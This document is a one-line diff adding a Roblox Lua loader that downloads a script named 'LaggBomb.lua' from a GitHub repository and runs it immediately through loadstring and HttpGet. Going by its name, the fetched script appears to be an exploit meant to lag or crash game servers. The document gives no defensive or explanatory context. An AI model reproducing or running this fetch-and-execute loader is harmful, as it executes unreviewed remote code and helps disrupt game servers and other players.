@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/Op-Brainrot/Lagg-Bomb/refs/heads/main/LaggBomb.lua"))()
